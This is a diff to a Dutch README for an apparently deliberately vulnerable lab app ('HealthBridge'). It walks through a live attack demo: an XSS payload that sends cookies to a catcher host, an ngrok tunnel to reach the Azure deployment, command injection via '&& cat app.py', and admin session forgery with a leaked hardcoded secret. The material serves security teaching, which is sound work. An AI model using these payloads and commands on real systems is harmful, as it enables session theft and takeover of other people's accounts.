@@ -136,52 +136,47 @@ Opties: `--catcher-host <ip>` als het slachtoffer op een andere machine zit,
 
 ## Handmatige live demo met een echte browser
 
-1. **Start de catcher** (aanvallersserver):
+`live_capture.py` start zélf een cookie-catcher en wacht op een echte login:
+
+1. **Start de capture** (met de reflected-vector):
    ```bash
-   python cookie_catcher.py --port 9000
+   python live_capture.py --url http://localhost:8080 --vector reflected
    ```
-2. **Aanvaller plant de payload** — log in op de app, ga naar **Berichten**
-   (`/notes`) en plaats dit bericht:
-   ```html
-   <script>new Image().src="http://localhost:9000/steal?c="+encodeURIComponent(document.cookie)</script>
-   ```
-3. **Slachtoffer** — log (in een ander/incognito-venster) in als bv.
-   `dr.peeters` / `Peeters!456` en open **Berichten**.
-4. In de terminal van de catcher verschijnt `[CAPTURED] session=...`.
-5. **Aanvaller hergebruikt** de cookie: DevTools → Application → Cookies →
-   waarde van `session` vervangen door de buitgemaakte waarde → refresh.
-   Je bent nu ingelogd als het slachtoffer.
+   Het script print een geprepareerde login-link met de XSS-payload.
+2. **Slachtoffer** — open die link in een incognitovenster en log in als bv.
+   `dr.peeters` / `Peeters!456`.
+3. De payload leest `document.cookie` (geen HttpOnly) en stuurt de session token
+   naar de catcher; het script neemt de sessie automatisch over en toont als wie.
+4. **Of handmatig hergebruiken:** DevTools → Application → Cookies → waarde van
+   `session` vervangen door de buitgemaakte waarde → refresh.
+
+*(Tegen de HTTPS Azure-app: zet de catcher achter een HTTPS-tunnel en geef die mee
+met `--catcher-url https://<jouw-ngrok>.ngrok-free.app/steal`.)*
 
 ---
 
-## Vervolg: van sessie naar volledige credential-dump
+## Vervolg: van sessie naar admin-overname
 
-Met de buitgemaakte sessie (of geldige creds) zet de aanval zich voort op de
-app-laag — zonder de cloud te raken:
+Met de buitgemaakte sessie zet de aanval zich voort op de app-laag — zonder de
+cloud te raken:
 
-```bash
-# 2. Command injection op /diagnostics -> RCE -> dump users-tabel -> kraak MD5
-python cmd_exploit.py --url http://localhost:8080 --cookie <buitgemaakte_session> --crack wordlist.txt
-#    of met geldige creds:
-python cmd_exploit.py --url http://localhost:8080 --login admin:admin123 --crack wordlist.txt
+1. **Command injection** op `/diagnostics` (handmatig in de browser). Het
+   Host-veld wordt in een shell geplakt (`CWE-78`, RCE). We lezen de broncode:
+   - `&& ls` → alle bestanden op de server
+   - `&& cat app.py` → **`app.secret_key = 'healthbridge2024'`**
 
-# los kraken van een eerder gedumpt bestand (gelijk aan: hashcat -m 0)
-python hash_cracker.py users_dump.txt wordlist.txt
-```
+2. **FINALE — session forgery** met het gevonden secret:
+   ```bash
+   python session_demo.py --secret healthbridge2024 --user admin --url http://localhost:8080
+   ```
+   Omdat `secret_key` hardcoded is (`CWE-798`, OWASP A02), kan een geldige
+   **admin**-cookie worden gesigneerd — **zonder** wachtwoord en **zonder** eerst
+   een sessie te stelen. MITRE **T1078** (Valid Accounts).
 
-`/diagnostics` plakt gebruikersinvoer in een shell (`CWE-78`). We injecteren een
-tweede commando dat de `users`-tabel uitleest; de wachtwoorden staan als
-**ongezouten MD5** (`CWE-916`) en worden met de woordenlijst gekraakt
-(7/7 accounts). MITRE: **T1059** (Command & Scripting Interpreter),
-**T1110.002** (Password Cracking).
-
-### Extra: session forgery via het hardcoded secret
-
-```bash
-python session_demo.py --secret healthbridge2024 --user admin --url http://localhost:8080
-```
-Omdat `secret_key` hardcoded is (`CWE-798`), kan een geldige admin-cookie worden
-gesigneerd **zonder** eerst een sessie te stelen.
+> **Bijkomende bevindingen (niet in de demo):** dezelfde command injection kan ook
+> de volledige `users`-tabel dumpen, en de wachtwoorden staan als **ongezouten
+> MD5** (`CWE-916`) — offline kraakbaar (`hashcat -m 0`). Beide staan in het
+> remediatie-rapport; de demo stopt bewust bij de admin-overname.
 
 ---
 
